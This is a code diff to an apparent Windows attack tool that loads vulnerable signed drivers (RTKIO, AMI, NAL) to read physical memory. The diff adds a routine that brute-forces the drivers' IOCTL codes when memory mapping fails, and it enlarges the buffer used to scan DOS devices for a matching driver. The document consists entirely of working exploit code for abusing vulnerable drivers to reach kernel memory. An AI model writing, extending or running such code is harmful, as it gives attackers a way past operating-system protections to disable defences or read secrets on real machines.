@@ -794,6 +794,59 @@ static BOOL SvcCreateBootDriver(LPCWSTR driverPath, LPCWSTR serviceName)
 }
 
 static BOOL g_PhysDbg = TRUE;
+static BOOL g_ProbesDone = FALSE;
+
+static void ProbeDriverIoctls(void)
+{
+    if (g_ProbesDone) return;
+    g_ProbesDone = TRUE;
+    DWORD ret = 0;
+    BYTE inBuf[32] = {0}, outBuf[64] = {0};
+    *(ULONG_PTR*)inBuf = 0x1000;
+    *(ULONG*)(inBuf+8) = 0x1000;
+
+    if (g_VulnType == VULN_RTKIO) {
+        LogInfo(L"RTKIO IOCTL probe (0x8000, func 0x800-0x810):");
+        for (DWORD fn = 0x800; fn <= 0x810; fn++) {
+            DWORD ioctl = (0x8000<<16) | (fn<<2);
+            memset(outBuf,0,sizeof(outBuf));
+            SetLastError(0);
+            BOOL ok = DeviceIoControl(g_hDev, ioctl, inBuf,16, outBuf,32, &ret, NULL);
+            DWORD e = GetLastError();
+            if (e != 1) {
+                LogInfo(L"  fn=0x%03X ioctl=%08X: %s err=%lu ret=%lu out0=%llX",
+                    fn, ioctl, ok?L"OK":L"FAIL", e, ret, *(ULONG64*)outBuf);
+            }
+        }
+        for (DWORD fn = 0x800; fn <= 0x810; fn++) {
+            DWORD ioctl = (0x8000<<16) | (fn<<2) | 3;
+            memset(outBuf,0,sizeof(outBuf));
+            SetLastError(0);
+            BOOL ok = DeviceIoControl(g_hDev, ioctl, inBuf,16, outBuf,32, &ret, NULL);
+            DWORD e = GetLastError();
+            if (e != 1) {
+                LogInfo(L"  fn=0x%03X NEITHER ioctl=%08X: %s err=%lu ret=%lu",
+                    fn, ioctl, ok?L"OK":L"FAIL", e, ret);
+            }
+        }
+    }
+    else if (g_VulnType == VULN_AMI) {
+        LogInfo(L"AMI IOCTL probe (0x22, common funcs):");
+        DWORD amiFuncs[] = {0x800,0x801,0x802,0x803,0x810,0x811,0x820,0x821,
+                            0xA00,0xA01,0xA02,0xA03,0xA04,0xA10,0xA11};
+        for (int i = 0; i < _countof(amiFuncs); i++) {
+            DWORD ioctl = (0x22<<16) | (amiFuncs[i]<<2);
+            memset(outBuf,0,sizeof(outBuf));
+            SetLastError(0);
+            BOOL ok = DeviceIoControl(g_hDev, ioctl, inBuf,12, outBuf,16, &ret, NULL);
+            DWORD e = GetLastError();
+            if (e != 1) {
+                LogInfo(L"  fn=0x%03X ioctl=%08X: %s err=%lu ret=%lu out0=%llX",
+                    amiFuncs[i], ioctl, ok?L"OK":L"FAIL", e, ret, *(ULONG64*)outBuf);
+            }
+        }
+    }
+}
 
 static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
 {
@@ -919,6 +972,7 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
                 g_RtkioMapIoctl = 4; g_RtkioWorkingIoctl = ioctls[0]; return TRUE;
             }
         }
+        if (g_PhysDbg) ProbeDriverIoctls();
         return FALSE;
     }
     else if (g_VulnType == VULN_NAL) {
@@ -966,7 +1020,7 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
             if (g_PhysDbg) LogInfo(L"AMI MAP[%d] ioctl=%08X: %s err=%lu in=%u out=%u VA=%llX",
                 ai, amiIoctls[ai], ioc?L"OK":L"FAIL", e1, (UINT)sizeof(in), (UINT)sizeof(out), (ULONG64)out.MappedVA);
         }
-        if (!ioc) return FALSE;
+        if (!ioc) { if(g_PhysDbg) ProbeDriverIoctls(); return FALSE; }
         if (!out.MappedVA) { if(g_PhysDbg) LogFail(L"AMI MAP returned VA=0"); return FALSE; }
         __try { RtlCopyMemory(buf, (PVOID)(out.MappedVA+off), sz); }
         __except(EXCEPTION_EXECUTE_HANDLER) {
@@ -1255,7 +1309,8 @@ static BOOL TryLoadVulnDriver(LPCWSTR basePath, LPCWSTR fileName,
             }
         }
         if (h==INVALID_HANDLE_VALUE) {
-            WCHAR devBuf[8192]; DWORD len = QueryDosDeviceW(NULL, devBuf, 8192);
+            WCHAR *devBuf = (WCHAR*)VirtualAlloc(NULL, 512*1024, MEM_COMMIT, PAGE_READWRITE);
+            DWORD len = devBuf ? QueryDosDeviceW(NULL, devBuf, 256*1024) : 0;
             if (len) {
                 LogInfo(L"TryLoad(%s): scanning DOS devices for driver match...", svcName);
                 for (WCHAR *p=devBuf; *p; p+=wcslen(p)+1) {
@@ -1270,6 +1325,7 @@ static BOOL TryLoadVulnDriver(LPCWSTR basePath, LPCWSTR fileName,
                     }
                 }
             }
+            if (devBuf) VirtualFree(devBuf, 0, MEM_RELEASE);
         }
     }
     if (h==INVALID_HANDLE_VALUE) {
